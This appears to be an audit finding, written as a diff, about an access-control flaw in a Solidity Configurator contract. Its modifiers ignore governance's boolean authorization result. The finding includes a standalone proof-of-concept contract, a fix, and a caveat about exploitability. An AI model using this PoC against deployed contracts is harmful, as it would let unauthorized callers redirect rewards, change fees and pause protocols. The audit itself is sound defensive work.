@@ -1,0 +1,59 @@
+1. **`onlyRole` (lines 153–156) and `checkRole` (lines 158–161): authorization results are ignored.**
+
+   **Reason:** Both governance methods return a boolean, but the modifiers neither require that result to be `true` nor otherwise reject `false`. If the governance implementation returns `false` for unauthorized callers, execution continues, allowing any caller to change privileged configuration.
+
+   **Affected functions in `Configurator.sol`:**
+   - DAO-only: `initToken` (166), `setMintVault` (177), `setMintVaultMaxSupply` (187), `setBadCollateralRatio` (194).
+   - TIMELOCK-protected: `setProtocolRewardsPool` (205), `setEUSDMiningIncentives` (215), `setvaultBurnPaused` (226), `setPremiumTradingEnabled` (235), `setRedemptionFee` (254), `setSafeCollateralRatio` (266), `setBorrowApy` (281), `setKeeperRatio` (292), `setTokenMiner` (303), `setMaxStableRatio` (314), `setFlashloanFee` (321), `setProtocolRewardsToken` (329).
+   - ADMIN-protected: `setvaultMintPaused` (245).
+
+   Unauthorized callers could whitelist their own vaults, redirect the rewards pool, change fees, and pause protocol operations.
+
+   **PoC (standalone Solidity reproduction; not executed):**
+   ```solidity
+   import "./Configurator.sol";
+
+   contract DenyingGovernance {
+       function checkOnlyRole(bytes32, address)
+           external pure returns (bool)
+       {
+           return false;
+       }
+
+       function checkRole(bytes32, address)
+           external pure returns (bool)
+       {
+           return false;
+       }
+   }
+
+   contract AccessControlPoC {
+       function testUnauthorizedChanges() external {
+           DenyingGovernance governance = new DenyingGovernance();
+           Configurator config =
+               new Configurator(address(governance), address(0));
+
+           // Governance denies every caller, including this contract.
+           config.setMintVault(address(this), true);
+           config.setProtocolRewardsPool(address(this));
+           config.setvaultMintPaused(address(this), true);
+
+           assert(config.mintVault(address(this)));
+           assert(config.getProtocolRewardsPool() == address(this));
+           assert(config.vaultMintPaused(address(this)));
+       }
+   }
+   ```
+
+   **Fix:** Require successful authorization in both modifiers:
+   ```solidity
+   require(
+       GovernanceTimelock.checkOnlyRole(role, msg.sender),
+       "Unauthorized"
+   );
+   // Likewise require GovernanceTimelock.checkRole(...) in checkRole.
+   ```
+
+   **Qualification:** The actual governance implementation is not provided. If it always **reverts** for unauthorized callers, these modifiers already propagate that revert, and this bypass is not exploitable. The PoC demonstrates the vulnerability when denial returns `false`, as permitted by the supplied interface.
+
+No additional access-control vulnerabilities are established from this file alone.
